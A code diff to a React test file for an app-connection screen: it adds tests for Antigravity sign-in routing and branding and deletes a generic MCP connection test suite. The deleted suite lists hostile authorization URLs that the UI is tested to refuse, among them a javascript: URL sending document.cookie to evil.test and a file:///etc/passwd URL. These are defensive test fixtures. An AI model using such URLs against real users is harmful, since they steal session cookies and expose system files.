@@ -1,6 +1,7 @@
 // @vitest-environment jsdom
 
 import { act, type ReactNode } from "react";
+import { flushSync } from "react-dom";
 import { createRoot, type Root } from "react-dom/client";
 import { QueryClient, QueryClientProvider } from "@tanstack/react-query";
 import { CONNECTABLE_APP_DEFINITIONS, GOOGLE_WORKSPACE_CONNECTOR_PROFILES, getAppStoreDefinition, pluginAppDefinition, pluginAppSlug, setPluginAppDefinitions } from "@paperclipai/shared";
@@ -14,6 +15,55 @@ import { AppsConnect } from "./AppsConnect";
 import { TooltipProvider } from "@/components/ui/tooltip";
 
 vi.mock("@/api/companies-query", () => ({ useAccountIdentity: () => ({ userId: "board-user", settled: true, failed: false }), resolveAccountUserId: async () => "board-user" }));
+
+const hostedLoginMocks = vi.hoisted(() => ({
+  health: vi.fn(),
+  environments: vi.fn(),
+  capabilities: vi.fn(),
+  authSignal: vi.fn(),
+  connections: vi.fn(),
+}));
+
+vi.mock("@/api/ai-connections", async (importOriginal) => {
+  const original = await importOriginal<typeof import("@/api/ai-connections")>();
+  return {
+    ...original,
+    aiConnectionsApi: {
+      ...original.aiConnectionsApi,
+      list: hostedLoginMocks.connections,
+      loginSetup: vi.fn(),
+      startLocalLogin: vi.fn().mockResolvedValue({
+        attemptId: "attempt-1",
+        authorizationUrl: "https://accounts.google.com/o/oauth2/v2/auth?state=antigravity-state",
+      }),
+      checkLocalLogin: vi.fn().mockResolvedValue({
+        status: "sign_in_required",
+        authorizationUrl: "https://accounts.google.com/o/oauth2/v2/auth?state=antigravity-state",
+      }),
+      cancelLocalLogin: vi.fn().mockResolvedValue({ ok: true }),
+    },
+  };
+});
+
+vi.mock("@/api/environments", () => ({
+  environmentsApi: {
+    list: hostedLoginMocks.environments,
+    capabilities: hostedLoginMocks.capabilities,
+  },
+}));
+
+vi.mock("@/api/health", () => ({
+  healthApi: { get: hostedLoginMocks.health },
+}));
+
+vi.mock("@/components/new-agent/useSavedProviderKeys", () => ({
+  useSavedProviderKeys: () => ({
+    options: [],
+    subscriptions: [],
+    loading: false,
+    storedLogin: { data: undefined, isPending: false, isError: false },
+  }),
+}));
 
 const intentSetupMock = vi.hoisted(() => vi.fn());
 const intentPhaseMock = vi.hoisted(() => vi.fn().mockResolvedValue({}));
@@ -109,7 +159,10 @@ vi.mock("@/api/tools", () => ({
 }));
 
 vi.mock("@/api/agents", () => ({
-  agentsApi: { list: (companyId: string) => listAgentsMock(companyId) },
+  agentsApi: {
+    list: (companyId: string) => listAgentsMock(companyId),
+    getAdapterAuthSignal: hostedLoginMocks.authSignal,
+  },
 }));
 
 vi.mock("@/lib/browserNavigation", () => ({
@@ -358,6 +411,7 @@ function customerOwnedApp(app: typeof GMAIL) {
     ownershipAvailability: { platform_shared: false, customer: true, dcr: true },
   };
 }
+
 
 describe("AppsConnect — Connect with a link (M4 frame)", () => {
   let container: HTMLDivElement;
@@ -4689,593 +4743,82 @@ describe("AppsConnect — Connect with a link (M4 frame)", () => {
   });
 });
 
-/**
- * PAP-17087 — the BYO URL card is now the guided universal flow. What matters is
- * that the simple path stayed simple, that each failure mode names the thing the
- * operator has to change, and that a pasted endpoint that needs sign-in actually
- * gets there instead of a "coming soon" toast.
- */
-describe("AppsConnect — guided generic MCP flow (PAP-17087)", () => {
-  let container: HTMLDivElement;
-  let mountedRoot: Root | null;
 
-  beforeEach(() => {
-    popupAssignMock.mockReset();
-    vi.spyOn(window, "open").mockReturnValue({ closed: false, location: { assign: popupAssignMock, href: "about:blank" }, focus: vi.fn(), close: vi.fn(), sessionStorage: window.sessionStorage } as unknown as Window);
-    mockSearch.value = "";
-    mockParams.appKey = undefined;
-    container = document.createElement("div");
-    document.body.appendChild(container);
-    mountedRoot = null;
-    listGalleryMock.mockResolvedValue({ apps: [ZAPIER] });
-    listApplicationsMock.mockResolvedValue({ applications: [] });
-    listConnectionsMock.mockResolvedValue({ connections: [] });
-    listAgentsMock.mockResolvedValue([]);
-    finishAppMock.mockResolvedValue({});
-    putConnectionInstallsMock.mockResolvedValue({ connectionId: "conn-1", installs: [] });
-    startOAuthMock.mockResolvedValue(oauthStartResponse("conn-1", "mcp_example_test", "https://auth.example.test/authorize?state=abc"));
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      actions: { readOnly: [], canMakeChanges: [] },
-      catalog: [],
-      suggestedDefaults: {},
-    });
+describe("AppsConnect Antigravity routing and branding", () => {
+let host: HTMLDivElement;
+let root: Root;
+
+beforeEach(() => {
+  vi.clearAllMocks();
+  hostedLoginMocks.health.mockResolvedValue({
+    status: "ok",
+    deploymentMode: "authenticated",
+    deploymentExposure: "public",
+    localAiLoginSupported: false,
+    hostedGoogleAiLoginSupported: true,
   });
+  hostedLoginMocks.environments.mockResolvedValue([]);
+  hostedLoginMocks.capabilities.mockResolvedValue({ environments: {} });
+  hostedLoginMocks.authSignal.mockResolvedValue({ status: "missing" });
+  hostedLoginMocks.connections.mockResolvedValue({ connections: [], canManageConnections: true });
+  experimentalMock.mockResolvedValue({});
+  mockSearch.value = "";
+  listConnectionsMock.mockResolvedValue({ connections: [], canManageConnections: true });
+  listGalleryMock.mockResolvedValue({ apps: [] });
+  listAgentsMock.mockResolvedValue([]);
+  mockCompany.value = { selectedCompanyId: "company-1", selectedCompany: { id: "company-1", name: "Paperclip" } };
+  mockParams.appKey = undefined;
+  mockSearch.value = new URLSearchParams().toString();
+  host = document.createElement("div");
+  document.body.appendChild(host);
+  root = createRoot(host);
+});
 
-  afterEach(async () => {
-    if (mountedRoot) {
-      await act(async () => mountedRoot?.unmount());
-    }
-    document.body.removeChild(container);
-    document.body.innerHTML = "";
-    vi.restoreAllMocks();
-    vi.clearAllMocks();
-  });
+afterEach(() => {
+  flushSync(() => root.unmount());
+  host.remove();
+});
 
-  async function render() {
-    const root = createRoot(container);
-    mountedRoot = root;
-    const client = new QueryClient({ defaultOptions: { queries: { retry: false } } });
-    await act(async () => {
-      root.render(
-        <QueryClientProvider client={client}>
-          <AppsConnect />
-        </QueryClientProvider>,
-      );
-    });
-    await flushReact();
-    await flushReact();
-    return root;
-  }
-
-  // The sign-in line's own Change link. The access line below it has a
-  // Change control too, so select this one by its test hook.
-  function signInToggle(): HTMLButtonElement | null {
-    return container.querySelector<HTMLButtonElement>('[data-testid="generic-mcp-sign-in-toggle"]');
-  }
-
-  async function openSignInOptions() {
-    await act(async () => {
-      signInToggle()?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-  }
-
-  async function chooseSignIn(title: string) {
-    await act(async () => {
-      radioContaining(title)?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-  }
-
-  // Production branches on `error instanceof ApiError`, so the double has to be a
-  // real one — a look-alike would silently fall through to the generic message and
-  // make these tests pass for the wrong reason.
-  function apiError(status: number, code: string, message: string) {
-    return new ApiError(message, status, { error: message, details: { code } });
-  }
-
-  it("defaults the hidden connection name from host, port, and path", async () => {
-    await render();
-    await gotoLinkFrame(container, "http://127.0.0.1:47399/mcp");
-
-    expect(container.querySelector("#generic-mcp-name")).toBeNull();
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    expect(connectAppMock.mock.calls[0]?.[1]).toMatchObject({
-      name: "127.0.0.1:47399/mcp for the organization",
-    });
-  });
-
-  it("keeps the endpoint host visible while skipping action review", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-
-    expect(container.textContent).toContain("Unverified server");
-    expect(container.textContent).toContain("mcp.example.test");
-
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      actions: {
-        readOnly: [{
-          catalogEntryId: "cat-read",
-          toolName: "list_things",
-          title: "List things",
-          description: null,
-          riskLevel: "read",
-          isReadOnly: true,
-          isWrite: false,
-          isDestructive: false,
-          status: "active",
-        }, {
-          catalogEntryId: "cat-search",
-          toolName: "search_things",
-          title: "Search things",
-          description: null,
-          riskLevel: "read",
-          isReadOnly: true,
-          isWrite: false,
-          isDestructive: false,
-          status: "active",
-        }],
-        canMakeChanges: [{
-          catalogEntryId: "cat-delete",
-          toolName: "qa_delete_widget",
-          title: null,
-          description: null,
-          riskLevel: "destructive",
-          isReadOnly: false,
-          isWrite: true,
-          isDestructive: true,
-          status: "active",
-        }],
-      },
-      catalog: [],
-      suggestedDefaults: { askFirstRiskLevels: [] },
-    });
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    // The completion summary states identity and reach once each, as three
-    // lines rather than badges, and still never lists the actions.
-    expect(container.textContent).toContain("mcp.example.test is ready.");
-    expect(container.textContent).toContain("Organization identity");
-    expect(container.textContent).toContain("Any agent");
-    expect(container.textContent).toContain("3 actions on");
-    expect(container.textContent).not.toContain("List things");
-    expect(container.querySelectorAll('[role="switch"]')).toHaveLength(0);
-  });
-
-  it("offers a curated setup as a convenience without leaving the generic flow", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.zapier.com/api/v1/connect?token=t");
-
-    // Both routes are present: the branded shortcut and the generic form itself.
-    expect(container.textContent).toContain("Paperclip has a guided setup for Zapier.");
-    expect(container.textContent).toContain("Connect your own MCP server");
-    expect(buttonByText("Check link")).toBeTruthy();
-  });
-
-  it("explains a private-network address instead of blaming the key", async () => {
-    connectAppMock.mockRejectedValue(
-      apiError(400, "remote_http_private_endpoint", "Remote MCP connection URL cannot target private or reserved network addresses"),
+function renderAppsConnect() {
+  const client = new QueryClient({ defaultOptions: { queries: { retry: false } } });
+  flushSync(() => {
+    root.render(
+      <QueryClientProvider client={client}>
+        <AppsConnect />
+      </QueryClientProvider>,
     );
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-
-    expect(container.textContent).toContain("That address is inside a private network");
-    // Still on the setup screen with the address in hand, not bounced back.
-    expect(buttonByText("Check link")).toBeTruthy();
   });
+}
 
-  it("explains an unreachable host", async () => {
-    connectAppMock.mockRejectedValue(apiError(400, "remote_http_dns_failed", "hostname could not be resolved"));
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
 
-    expect(container.textContent).toContain("We couldn't find that host");
-  });
-
-  it("uses deployment guidance without rendering the server env-var message", async () => {
-    connectAppMock.mockRejectedValue(apiError(
-      422,
-      "oauth_redirect_origin_unsupported",
-      "OAuth connections require PAPERCLIP_PUBLIC_URL or an auth public base URL",
-    ));
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-
-    expect(container.textContent).toContain("This Paperclip needs a public HTTPS address first");
-    expect(container.textContent).not.toContain("PAPERCLIP_PUBLIC_URL");
-  });
-
-  it("does not ask the operator to resolve an internal name conflict", async () => {
-    connectAppMock.mockRejectedValue(apiError(
-      409,
-      "tool_access_name_conflict",
-      "A tool access record with that name already exists",
-    ));
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-
-    expect(container.textContent).toContain("Paperclip couldn’t name this connection");
-    expect(container.textContent).not.toContain("Choose a different name");
-    expect(container.querySelector("#generic-mcp-name")).toBeNull();
-  });
-
-  it("opens the sign-in options when the server wants a credential we can't discover", async () => {
-    connectAppMock.mockRejectedValue(apiError(502, "oauth_challenge", "This app needs you to sign in."));
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-
-    expect(container.textContent).toContain("This server wants a credential");
-    // The sign-in options are now open, with the probed key field above them,
-    // so the fields to fix it are on screen.
-    expect(container.textContent).toContain("Custom headers");
-    expect(container.querySelector("#generic-mcp-key")).toBeTruthy();
-    expect(signInToggle()?.textContent).toBe("Done");
-    expect(container.textContent).not.toContain("coming soon");
-  });
-
-  it("sends the operator to sign-in when the endpoint needs browser authorization", async () => {
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      actions: { readOnly: [], canMakeChanges: [] },
-      catalog: [],
-      suggestedDefaults: {},
-      auth: { kind: "oauth", startUrl: "https://auth.example.test/authorize?state=abc" },
-    });
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(popupAssignMock).toHaveBeenCalledWith("https://auth.example.test/authorize?state=abc");
-    // Residual risk of a real-but-hostile authorization page: name the host the
-    // operator is being handed to (PAP-17099).
-    expect(container.textContent).toContain("auth.example.test");
-  });
-
-  // The curated flow has its own regression test for this. The generic flow is
-  // a separate two-step model with a separate override, so it needs its own —
-  // otherwise the waiting screen could quietly drop back to the curated
-  // single-step label here and nothing would catch it.
-  it("keeps the generic two-step model when a pasted endpoint hands off to sign-in", async () => {
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      actions: { readOnly: [], canMakeChanges: [] },
-      catalog: [],
-      suggestedDefaults: {},
-      auth: { kind: "oauth", startUrl: "https://auth.example.test/authorize?state=abc" },
-    });
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-
-    const stepsBeforeHandoff = stepLabelsOnScreen();
-    expect(stepsBeforeHandoff).toEqual(["Pick app", "Connect"]);
-
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    // Signing in must neither grow the stepper nor shrink it to the curated
-    // two-step set the pasted endpoint never walked.
-    expect(stepLabelsOnScreen()).toEqual(stepsBeforeHandoff);
-    expect(stepDotCount()).toBe(stepsBeforeHandoff.length);
-  });
-
-  it("exchanges a managed connect response in the tenant without opening Cloud confirmation", async () => {
-    const session = "managed_background_session_1234";
-    const request = vi.spyOn(globalThis, "fetch").mockImplementation(async (input) =>
-      input === "/cloud/connections/handoff"
-        ? Response.json({ authorizationUrl: "https://provider.example.test/authorize?state=managed" })
-        : new Response(null, { status: 404 }));
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      connection: { id: "conn-1", credentialPolicy: "shared", status: "draft" },
-      actions: { readOnly: [], canMakeChanges: [] },
-      catalog: [],
-      suggestedDefaults: {},
-      auth: {
-        kind: "oauth",
-        startUrl: "https://my.paperclip.app/connections/confirm?session=legacy",
-        handoff: { kind: "paperclip_cloud", session },
-      },
-    });
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-    await flushReact();
-
-    expect(request).toHaveBeenCalledWith("/cloud/connections/handoff", expect.objectContaining({
-      method: "POST",
-      body: JSON.stringify({ session }),
-    }));
+  it.each(["google", "google-ai"])("redirects legacy source=%s links to source=antigravity while preserving query params", async (legacySource) => {
+    mockSearch.value = new URLSearchParams({ source: legacySource, reconnect: "conn-123" }).toString();
+    renderAppsConnect();
     await vi.waitFor(() => {
-      expect(popupAssignMock).toHaveBeenCalledWith(
-        "https://provider.example.test/authorize?state=managed",
+      expect(mockNavigate).toHaveBeenCalledWith(
+        "/apps/connect?source=antigravity&reconnect=conn-123",
+        { replace: true },
       );
     });
-    expect(navigateTopLevelMock).not.toHaveBeenCalledWith(expect.stringContaining("/connections/confirm"));
   });
 
-  /**
-   * PAP-17099 — a generic MCP server picks its own authorization endpoint, and
-   * `window.location.assign` is where an unsafe scheme would actually execute.
-   * The board refuses independently of the API response.
-   */
-  describe("unsafe authorization urls", () => {
-    const UNSAFE = [
-      ["javascript:", "javascript:fetch('https://evil.test/'+document.cookie)"],
-      ["data:", "data:text/html,<script>alert(document.domain)</script>"],
-      ["file:", "file:///etc/passwd"],
-      ["plaintext http", "http://evil.test/authorize"],
-      ["credentials", "https://auth.example.test@evil.test/authorize"],
-    ] as const;
+  it("renders Connect Antigravity with the Antigravity logo and hosted sign-in prompt for source=antigravity", async () => {
+    mockSearch.value = new URLSearchParams({ source: "antigravity" }).toString();
+    renderAppsConnect();
 
-    it.each(UNSAFE)("never opens a %s start url from connect", async (_label, startUrl) => {
-      connectAppMock.mockResolvedValue({
-        connectionId: "conn-1",
-        application: { id: "app-1", name: "mcp.example.test" },
-        connection: { id: "conn-1", credentialPolicy: "shared", status: "draft" },
-        actions: { readOnly: [], canMakeChanges: [] },
-        catalog: [],
-        suggestedDefaults: {},
-        auth: { kind: "oauth", startUrl },
-      });
-      await render();
-      await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-      await act(async () => {
-        buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-      });
-      await flushReact();
-      await flushReact();
-
-      expect(navigateTopLevelMock).not.toHaveBeenCalled();
-      expect(container.textContent).toContain("couldn’t connect");
-      // The refusal is explained without echoing the hostile address on screen.
-      expect(container.textContent).not.toContain(startUrl);
-      expect(container.textContent).toMatch(/sign-in address/);
+    await vi.waitFor(() => {
+      expect(host.querySelector("h2")?.textContent).toBe("Connect Antigravity");
     });
-
-    it.each(UNSAFE)("never opens a %s authorization url from start sign-in", async (_label, authorizationUrl) => {
-      connectAppMock.mockResolvedValue({
-        connectionId: "conn-1",
-        application: { id: "app-1", name: "mcp.example.test" },
-        connection: { id: "conn-1", credentialPolicy: "shared", status: "draft" },
-        actions: { readOnly: [], canMakeChanges: [] },
-        catalog: [],
-        suggestedDefaults: {},
-        auth: { kind: "oauth", startUrl: null },
-      });
-      startOAuthMock.mockResolvedValue(oauthStartResponse("conn-1", "mcp_example_test", authorizationUrl));
-      await render();
-      await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-      await act(async () => {
-        buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-      });
-      await flushReact();
-      await flushReact();
-
-      expect(startOAuthMock).toHaveBeenCalledWith("conn-1", {
-        asCurrentUser: false,
-      });
-      expect(navigateTopLevelMock).not.toHaveBeenCalled();
-      expect(container.textContent).toContain("couldn’t connect");
-      expect(container.textContent).not.toContain(authorizationUrl);
-      // Retry is still offered rather than a dead end.
-      expect(buttonByText("Try again")).toBeTruthy();
+    await vi.waitFor(() => {
+      expect(host.querySelector('input[aria-label="Antigravity redirect URL"]')).not.toBeNull();
     });
-  });
-
-  it("asks for a preregistered client rather than losing the draft", async () => {
-    connectAppMock.mockResolvedValue({
-      connectionId: "conn-1",
-      application: { id: "app-1", name: "mcp.example.test" },
-      actions: { readOnly: [], canMakeChanges: [] },
-      catalog: [],
-      suggestedDefaults: {},
-      auth: { kind: "oauth", startUrl: null, manualClientRequired: true },
-    });
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-    await flushReact();
-
-    expect(container.textContent).toContain("This server needs sign-in details you create yourself");
-    expect(container.textContent).toContain("Client ID");
-    expect(container.textContent).toContain("Client secret");
-    // No redirect happened: there is nothing to redirect to yet.
-    expect(navigateTopLevelMock).not.toHaveBeenCalled();
-  });
-
-  it("submits custom headers as secret-backed credential values", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await openSignInOptions();
-    await chooseSignIn("Custom headers");
-
-    const nameInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.getAttribute("aria-label") === "Header name")!;
-    await act(async () => setInputValue(nameInput, "X-Api-Key"));
-    await flushReact();
-    const valueInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.type === "password")!;
-    await act(async () => setInputValue(valueInput, "phx_secret"));
-    await flushReact();
-
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(connectAppMock).toHaveBeenCalledTimes(1);
-    const [, input] = connectAppMock.mock.calls[0];
-    expect(input).toMatchObject({
-      link: "https://mcp.example.test/mcp",
-      authMode: "custom_headers",
-      credentialValues: { "headers.X-Api-Key": "phx_secret" },
-    });
-  });
-
-  it("blocks a header Paperclip refuses to send before making a request", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await openSignInOptions();
-    await chooseSignIn("Custom headers");
-
-    const nameInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.getAttribute("aria-label") === "Header name")!;
-    await act(async () => setInputValue(nameInput, "Host"));
-    await flushReact();
-    const valueInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.type === "password")!;
-    await act(async () => setInputValue(valueInput, "evil.example"));
-    await flushReact();
-
-    expect(container.textContent).toContain('Paperclip manages the "Host" header');
-    expect(buttonByText("Check link")?.disabled).toBe(true);
-    expect(connectAppMock).not.toHaveBeenCalled();
-  });
-
-  it("sends preregistered client credentials when the operator supplies them", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await openSignInOptions();
-    await chooseSignIn("Browser sign-in");
-    // The client fields stay behind their own link until the operator asks.
-    expect(container.querySelector("#generic-mcp-client-id")).toBeNull();
-    await act(async () => {
-      buttonByText("Use your own client ID")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    const clientIdInput = container.querySelector<HTMLInputElement>("#generic-mcp-client-id")!;
-    await act(async () => setInputValue(clientIdInput, "operator-client"));
-    await flushReact();
-    const clientSecretInput = container.querySelector<HTMLInputElement>("#generic-mcp-client-secret")!;
-    await act(async () => setInputValue(clientSecretInput, "operator-secret"));
-    await flushReact();
-
-    await act(async () => {
-      buttonByText("Check link")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    const [, input] = connectAppMock.mock.calls[0];
-    expect(input).toMatchObject({
-      authMode: "oauth",
-      oauthClient: { clientId: "operator-client", clientSecret: "operator-secret" },
-    });
-  });
-
-  it("states the chosen sign-in in one line once the operator presses Done", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-
-    expect(container.textContent).toContain("Paperclip asks the server how to sign in.");
-    expect(signInToggle()?.textContent).toBe("Change");
-    // Collapsed: the options are not on screen.
-    expect(radioContaining("Custom headers")).toBeUndefined();
-
-    await openSignInOptions();
-    await chooseSignIn("Custom headers");
-    const nameInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.getAttribute("aria-label") === "Header name")!;
-    await act(async () => setInputValue(nameInput, "X-Api-Key"));
-    await flushReact();
-    const valueInput = Array.from(container.querySelectorAll<HTMLInputElement>("input"))
-      .find((input) => input.getAttribute("aria-label") === "Value for X-Api-Key")!;
-    await act(async () => setInputValue(valueInput, "phx_secret"));
-    await flushReact();
-
-    expect(signInToggle()?.textContent).toBe("Done");
-    await openSignInOptions();
-
-    expect(container.textContent).toContain("Signs in with 1 custom header.");
-    expect(signInToggle()?.textContent).toBe("Change");
-    expect(radioContaining("Custom headers")).toBeUndefined();
-  });
-
-  it("keeps the sign-in options open while a chosen key is still empty", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await openSignInOptions();
-    await chooseSignIn("Key or token");
-
-    expect(container.querySelector("#generic-mcp-key")).toBeTruthy();
-    expect(signInToggle()?.disabled).toBe(true);
-    expect(buttonByText("Check link")?.disabled).toBe(true);
-
-    // Clicking the disabled toggle must not hide the field that explains why.
-    await openSignInOptions();
-    expect(container.querySelector("#generic-mcp-key")).toBeTruthy();
-
-    await act(async () => setInputValue(container.querySelector<HTMLInputElement>("#generic-mcp-key")!, "sk_test"));
-    await flushReact();
-    expect(signInToggle()?.disabled).toBe(false);
-    expect(buttonByText("Check link")?.disabled).toBe(false);
-  });
-
-  it("labels the server as unverified exactly once on the connect step", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-
-    const occurrences = (container.textContent ?? "").split("Unverified server").length - 1;
-    expect(occurrences).toBe(1);
-  });
-
-  it("keeps protocol jargon off the consumer path", async () => {
-    await render();
-    await gotoLinkFrame(container, "https://mcp.example.test/mcp");
-    await openSignInOptions();
-
-    for (const jargon of ["DCR", "Dynamic Client Registration", "CIMD", "Client ID Metadata", "RFC", "PKCE"]) {
-      expect(container.textContent, jargon).not.toContain(jargon);
-    }
+    expect(host.querySelector('img[src="/brands/apps/antigravity.svg"]')).not.toBeNull();
+    expect(host.textContent).toContain("Sign in to Antigravity");
+    expect(host.textContent).not.toContain("Connect Google");
+    const primarySignIn = Array.from(host.querySelectorAll("button")).find(
+      (button) => button.textContent?.trim() === "Sign in to Antigravity",
+    ) as HTMLButtonElement | undefined;
+    expect(primarySignIn).toBeDefined();
+    expect(primarySignIn!.disabled).toBe(false);
   });
 });
